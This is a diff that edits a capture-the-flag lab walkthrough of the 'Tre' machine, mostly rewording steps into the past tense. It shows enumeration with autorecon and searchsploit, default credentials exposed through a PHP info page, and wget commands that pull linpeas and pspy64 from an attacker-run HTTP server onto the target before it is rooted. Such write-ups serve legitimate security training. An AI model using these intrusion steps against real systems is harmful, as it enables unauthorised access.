@@ -2,7 +2,7 @@
 
 ## Initial access
 
-Run `autorecon` to enumerate the target:
+Ran `autorecon` to enumerate the target:
 
 ```
 sudo autorecon 192.168.249.84
@@ -20,7 +20,7 @@ Open ports discovered:
     - `http://192.168.249.84/mantisbt/`
 - **8082** — HTTP (nginx 1.14.2)
 
-Browse to `http://192.168.249.84/info.php`. The `$_SERVER` PHP variables reveal authentication credentials:
+Browsed to `http://192.168.249.84/info.php`. The `$_SERVER` PHP variables reveal authentication credentials:
 
 ```
 ## PHP Variables
@@ -30,18 +30,18 @@ Browse to `http://192.168.249.84/info.php`. The `$_SERVER` PHP variables reveal 
 |$_SERVER['PHP_AUTH_PW']|admin|
 ```
 
-Browse to `http://192.168.249.84/cms/site/`. A potential user "Alan Smith" is found on `http://192.168.249.84/cms/site/blog.html`. No login page is present.
+Browsed to `http://192.168.249.84/cms/site/`. A potential user "Alan Smith" is found on `http://192.168.249.84/cms/site/blog.html`. No login page is present.
 
-Browse to `http://192.168.249.84/system`. Login with `admin:admin` redirects to `http://192.168.249.84/system/login_page.php`, which appears to be the same page as `http://192.168.249.84/mantisbt/login_page.php`.
+Browsed to `http://192.168.249.84/system`. Login with `admin:admin` redirects to `http://192.168.249.84/system/login_page.php`, which appears to be the same page as `http://192.168.249.84/mantisbt/login_page.php`.
 
-Browse to `http://192.168.249.84/adminer.php`. Adminer version 4.7.7 is running. No exploits were found via `searchsploit`.
+Browsed to `http://192.168.249.84/adminer.php`. Adminer version 4.7.7 is running. No exploits were found via `searchsploit`.
 
-Browse to `http://192.168.249.84/mantisbt/`. This redirects to `http://192.168.249.84/mantisbt/login_page.php`.
+Browsed to `http://192.168.249.84/mantisbt/`. This redirects to `http://192.168.249.84/mantisbt/login_page.php`.
 
-Check the vulnerability of MantisBT using `searchsploit`:
+Checked the vulnerability of MantisBT using `searchsploit`:
 
 ```
-searchsploit mantis                 
+searchsploit mantis
 ----------------------------------------------------------------------------------- ---------------------------------
  Exploit Title                                                                     |  Path
 ----------------------------------------------------------------------------------- ---------------------------------
@@ -118,7 +118,7 @@ Credit: [Pranqster — Proving Grounds Play: Tre](https://pranqsterslair.com/tre
 
 ## Privilege escalation
 
-Upload `linpeas.sh` to the target. On the attacking machine, start a Python HTTP server:
+Uploaded `linpeas.sh` to the target. On the attacking machine, start a Python HTTP server:
 
 ```
 python3 -m http.server 9001
@@ -134,11 +134,11 @@ www-data@lab-pg-20-debian10-tre1-245-199:/tmp$ which wget
 www-data@lab-pg-20-debian10-tre1-245-199:/tmp$ wget http://192.168.45.189:9001/linux/enum/linpeas.sh
 ```
 
-Run `linpeas.sh` to enumerate privilege escalation vectors:
+Ran `linpeas.sh` to enumerate privilege escalation vectors:
 
 ```
-www-data@lab-pg-20-debian10-tre1-245-199:/tmp$ chmod +x linpeas.sh 
-www-data@lab-pg-20-debian10-tre1-245-199:/tmp$ ./linpeas.sh 
+www-data@lab-pg-20-debian10-tre1-245-199:/tmp$ chmod +x linpeas.sh
+www-data@lab-pg-20-debian10-tre1-245-199:/tmp$ ./linpeas.sh
 ```
 
 Important findings:
@@ -171,7 +171,7 @@ tre@lab-pg-20-debian10-tre1-245-199:~$ whoami
 tre
 ```
 
-Upload and run `linpeas.sh` again as `tre`:
+Uploaded and run `linpeas.sh` again as `tre`:
 
 ```
 # Host
@@ -189,7 +189,7 @@ tre@lab-pg-20-debian10-tre1-245-199:/tmp$ wget http://192.168.45.189:9001/linux/
 ```
 
 ```
-tre@lab-pg-20-debian10-tre1-245-199:/tmp$ chmod +x linpeas.sh 
+tre@lab-pg-20-debian10-tre1-245-199:/tmp$ chmod +x linpeas.sh
 tre@lab-pg-20-debian10-tre1-245-199:/tmp$ ./linpeas.sh
 ```
 
@@ -217,7 +217,7 @@ Use `pspy64` to monitor for hidden processes:
 ```
 tre@lab-pg-20-debian10-tre1-245-199:/tmp$ wget http://192.168.45.189:9001/linux/enum/pspy64
 
-tre@lab-pg-20-debian10-tre1-245-199:/tmp$ chmod +x pspy64 
+tre@lab-pg-20-debian10-tre1-245-199:/tmp$ chmod +x pspy64
 tre@lab-pg-20-debian10-tre1-245-199:/tmp$ ./pspy64
 ...
 2026/11/06 23:36:52 CMD: UID=0     PID=1759   | /bin/bash /usr/bin/check-system
@@ -261,7 +261,7 @@ root
 Retrieve the `proof.txt` flag:
 
 ```
-root@lab-pg-20-debian10-tre1-245-199:/root# cat proof.txt 
+root@lab-pg-20-debian10-tre1-245-199:/root# cat proof.txt
 ad306a63fae01b82eb79bcedb00020e2
 ```
 
